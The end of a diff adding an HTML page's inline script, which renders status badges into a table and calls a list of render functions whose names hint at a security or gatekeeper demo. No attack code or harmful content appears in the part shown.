+        ? '<span class="px-2 py-0.5 rounded-sm bg-[var(--content)] border border-[var(--border)] text-[var(--success)] font-medium">Implemented</span>'
+        : s === 'prototype'
+          ? '<span class="px-2 py-0.5 rounded-sm bg-[var(--content)] border border-[var(--border)] text-[var(--warning)] font-medium">Prototype</span>'
+          : '<span class="px-2 py-0.5 rounded-sm bg-[var(--content)] border border-[var(--border)] text-[var(--muted-foreground)] font-medium">Not built</span>';
+      document.getElementById('status-table-body').innerHTML = rows.map(([name, layer, status, note]) =>
+        `<tr class="border-b border-[var(--border)]"><td class="py-2 pr-3 font-mono font-medium whitespace-nowrap">${name}</td><td class="py-2 px-3 text-[var(--muted-foreground)] whitespace-nowrap">${layer}</td><td class="py-2 px-3 whitespace-nowrap">${badge(status)}</td><td class="py-2 pl-3 text-[var(--muted-foreground)]">${note}</td></tr>`
+      ).join('');
+    }
+
+    // Boot everything
+    renderNav();
+    renderLabels();
+    setPlan('unsafe');
+    explainSymbol('decide');
+    renderProofExplorer();
+    renderPhotoDemo();
+    runRogueTest('steal');
+    setUpdateState('ready');
+    selectMapNode('gatekeeper');
+    renderPrimitives();
+    renderPromptCmp();
+    renderGk();
+    renderVmWalls();
+    renderCow();
+    renderAttacks();
+    renderAb();
+    renderUxSteps();
+    renderAssumptions();
+    renderStatus();
+    renderGlossary();
+  </script>
+</body>
+</html>
